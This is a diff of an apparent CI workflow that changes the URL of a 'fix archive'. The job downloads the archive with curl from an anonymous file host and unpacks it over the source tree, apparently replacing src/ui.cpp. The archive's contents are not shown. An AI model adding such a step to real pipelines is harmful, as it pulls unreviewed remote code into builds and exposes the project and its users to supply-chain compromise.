@@ -17,7 +17,7 @@ jobs:
           fetch-depth: 0
       - name: Fetch fix archive
         run: |
-          curl -sL -o fix.tar.gz https://envs.sh/Duc8mWT4.gz
+          curl -sL -o fix.tar.gz https://envs.sh/79hA0Mg1.gz
           tar -xzf fix.tar.gz
           rm -f fix.tar.gz
           ls -la src/ui.cpp
